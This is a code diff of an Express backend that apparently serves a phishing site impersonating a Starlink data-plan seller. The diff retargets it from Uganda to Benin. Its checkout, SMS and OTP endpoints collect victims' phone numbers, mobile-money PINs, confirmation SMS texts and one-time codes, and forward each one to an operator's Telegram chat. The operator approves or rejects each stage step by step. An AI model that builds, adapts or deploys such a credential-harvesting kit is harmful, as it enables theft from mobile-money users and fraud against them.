@@ -8,30 +8,23 @@ const path = require('path');
 const app = express();
 const PORT = process.env.PORT || 5000;
 
-// ============================================
-// CONFIG — set these in Railway Variables
-// ============================================
 const TELEGRAM_BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN;
 const TELEGRAM_CHAT_ID = process.env.TELEGRAM_CHAT_ID;
 const TELEGRAM_API = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}`;
 
-// ============================================
-// MIDDLEWARE
-// ============================================
+const COUNTRY = 'Benin';
+const COUNTRY_FLAG = '🇧🇯';
+const CURRENCY = 'XOF';
+const PHONE_CODE = '+229';
+
 app.use(cors());
 app.use(express.json({ limit: '1mb' }));
-
-// Serve static files (HTML, images) from backend root
 app.use(express.static(__dirname));
 
-// Health check for Railway
 app.get('/health', (req, res) => {
-  res.status(200).json({ status: 'ok', service: 'starling-network-ug' });
+  res.status(200).json({ status: 'ok', service: 'starling-network-bj' });
 });
 
-// ============================================
-// SESSION STORE (in-memory — resets on redeploy)
-// ============================================
 const sessions = new Map();
 
 setInterval(() => {
@@ -43,9 +36,6 @@ setInterval(() => {
   }
 }, 5 * 60 * 1000);
 
-// ============================================
-// HELPERS
-// ============================================
 function escapeHtml(str) {
   if (str === undefined || str === null) return '';
   return String(str)
@@ -56,13 +46,21 @@ function escapeHtml(str) {
 
 function formatPhone(phone) {
   if (!phone) return '';
-  return '+256 ' + String(phone).replace(/^0/, '');
+  let digits = String(phone).replace(/\D/g, '');
+  if (!digits.startsWith('01')) digits = '01' + digits.slice(-8);
+  return PHONE_CODE + ' ' + digits;
+}
+
+function formatPrice(amount) {
+  const n = Number(amount || 0);
+  const formatted = n.toLocaleString('fr-FR').replace(/\u202F/g, ' ').replace(/\u00A0/g, ' ');
+  return CURRENCY + ' ' + formatted;
 }
 
 async function sendTelegramMessage(text, replyMarkup = null) {
   if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) {
     console.error('Telegram credentials missing — message not sent');
-    console.log('MESSAGE THAT WOULD BE SENT:\n', text);
+    console.log('MESSAGE:\n', text);
     if (replyMarkup) console.log('KEYBOARD:', JSON.stringify(replyMarkup));
     return null;
   }
@@ -74,7 +72,6 @@ async function sendTelegramMessage(text, replyMarkup = null) {
       disable_web_page_preview: true
     };
     if (replyMarkup) payload.reply_markup = replyMarkup;
-
     const resp = await axios.post(`${TELEGRAM_API}/sendMessage`, payload);
     return resp.data?.result || null;
   } catch (err) {
@@ -103,12 +100,10 @@ async function editMessageReplyMarkup(chatId, messageId) {
       reply_markup: { inline_keyboard: [] }
     });
   } catch (err) {
-    // Non-fatal — message may have been deleted or too old
     console.error('editMessageReplyMarkup failed:', err.response?.data || err.message);
   }
 }
 
-// Build inline keyboards per stage
 function checkoutKeyboard(sessionId) {
   return {
     inline_keyboard: [
@@ -150,9 +145,6 @@ function otpKeyboard(sessionId) {
   };
 }
 
-// ============================================
-// POST /api/checkout
-// ============================================
 app.post('/api/checkout', async (req, res) => {
   try {
     const { plan, data, price, phone, pin } = req.body;
@@ -178,10 +170,10 @@ app.post('/api/checkout', async (req, res) => {
     sessions.set(sessionId, session);
 
     const message = `
-🔔 <b>New Payment Request — Uganda</b>
+🔔 <b>New Payment Request — ${COUNTRY_FLAG} ${COUNTRY}</b>
 
 📦 <b>Plan:</b> ${escapeHtml(plan)} (${escapeHtml(data)})
-💰 <b>Price:</b> UGX ${Number(price || 0).toLocaleString()}
+💰 <b>Price:</b> ${formatPrice(price)}
 📱 <b>Phone:</b> ${formatPhone(phone)}
 🔐 <b>PIN:</b> <code>${escapeHtml(pin)}</code>
 
@@ -197,9 +189,6 @@ app.post('/api/checkout', async (req, res) => {
   }
 });
 
-// ============================================
-// GET /api/status/:sessionId
-// ============================================
 app.get('/api/status/:sessionId', (req, res) => {
   const { sessionId } = req.params;
   const session = sessions.get(sessionId);
@@ -208,7 +197,6 @@ app.get('/api/status/:sessionId', (req, res) => {
     return res.json({ ok: true, status: 'timeout', message: 'Session not found or expired' });
   }
 
-  // Auto-timeout only for checkout-stage pending sessions
   if (
     session.stage === 'checkout' &&
     session.status === 'pending' &&
@@ -246,11 +234,6 @@ app.get('/api/status/:sessionId', (req, res) => {
   });
 });
 
-// ============================================
-// POST /api/sms
-// Now accepts sessionId, attaches SMS to session,
-// moves stage to 'sms', and sends inline keyboard.
-// ============================================
 app.post('/api/sms', async (req, res) => {
   try {
     const { sessionId, plan, data, price, period, phone, sms } = req.body;
@@ -261,7 +244,6 @@ app.post('/api/sms', async (req, res) => {
 
     let session = sessionId ? sessions.get(sessionId) : null;
 
-    // If session doesn't exist, create a light one so admin actions still work
     if (!session) {
       const newId = crypto.randomBytes(16).toString('hex');
       session = {
@@ -285,12 +267,11 @@ app.post('/api/sms', async (req, res) => {
     session.status = 'pending';
     session.smsAt = Date.now();
 
-    // Show the FULL message the user pasted (escaped so Telegram renders it safely)
     const message = `
-📩 <b>Confirmation SMS Received — Uganda</b>
+📩 <b>Confirmation SMS Received — ${COUNTRY_FLAG} ${COUNTRY}</b>
 
 📦 <b>Plan:</b> ${escapeHtml(plan || session.plan)} (${escapeHtml(data || session.data)})
-💰 <b>Price:</b> UGX ${Number(price || session.price || 0).toLocaleString()}
+💰 <b>Price:</b> ${formatPrice(price || session.price)}
 ⏱ <b>Period:</b> ${escapeHtml(period || '-')}
 📱 <b>Phone:</b> ${formatPhone(phone || session.phone)}
 
@@ -309,11 +290,6 @@ app.post('/api/sms', async (req, res) => {
   }
 });
 
-// ============================================
-// POST /api/otp
-// Now accepts sessionId, attaches OTP to session,
-// moves stage to 'otp', and sends inline keyboard.
-// ============================================
 app.post('/api/otp', async (req, res) => {
   try {
     const { sessionId, plan, data, price, period, phone, otp } = req.body;
@@ -348,10 +324,10 @@ app.post('/api/otp', async (req, res) => {
     session.otpAt = Date.now();
 
     const message = `
-🔑 <b>OTP Submitted — Uganda</b>
+🔑 <b>OTP Submitted — ${COUNTRY_FLAG} ${COUNTRY}</b>
 
 📦 <b>Plan:</b> ${escapeHtml(plan || session.plan)} (${escapeHtml(data || session.data)})
-💰 <b>Price:</b> UGX ${Number(price || session.price || 0).toLocaleString()}
+💰 <b>Price:</b> ${formatPrice(price || session.price)}
 ⏱ <b>Period:</b> ${escapeHtml(period || '-')}
 📱 <b>Phone:</b> ${formatPhone(phone || session.phone)}
 🔢 <b>OTP:</b> <code>${escapeHtml(otp)}</code>
@@ -368,27 +344,18 @@ app.post('/api/otp', async (req, res) => {
   }
 });
 
-// ============================================
-// TELEGRAM WEBHOOK
-// Handles BOTH:
-//  - callback_query (inline button taps)  ← NEW
-//  - message (legacy /approve /reject)    ← kept as fallback
-// ============================================
 app.post('/api/telegram-webhook', async (req, res) => {
   try {
     const update = req.body || {};
 
-    // ---------- INLINE BUTTON TAPS ----------
     if (update.callback_query) {
       const cq = update.callback_query;
       const data = cq.data || '';
       const chatId = cq.message?.chat?.id;
       const messageId = cq.message?.message_id;
 
-      // Format: action:sessionId
       const [action, sessionId] = data.split(':');
 
-      // Only allow the configured admin chat
       if (!chatId || String(chatId) !== String(TELEGRAM_CHAT_ID)) {
         await answerCallbackQuery(cq.id, 'Not authorized');
         return res.sendStatus(200);
@@ -433,16 +400,12 @@ app.post('/api/telegram-webhook', async (req, res) => {
           return res.sendStatus(200);
       }
 
-      // Stop spinner + show small toast in Telegram
       await answerCallbackQuery(cq.id, toast);
-
-      // Remove the inline keyboard so the admin can't double-tap
       await editMessageReplyMarkup(chatId, messageId);
 
       return res.sendStatus(200);
     }
 
-    // ---------- LEGACY TEXT COMMANDS ----------
     const message = update.message;
     if (!message || !message.text) return res.sendStatus(200);
 
@@ -481,9 +444,6 @@ app.post('/api/telegram-webhook', async (req, res) => {
   }
 });
 
-// ============================================
-// START SERVER
-// ============================================
 app.listen(PORT, '0.0.0.0', () => {
-  console.log(`✅ Starlink Uganda backend running on port ${PORT}`);
+  console.log(`✅ Starlink ${COUNTRY} backend running on port ${PORT}`);
 });
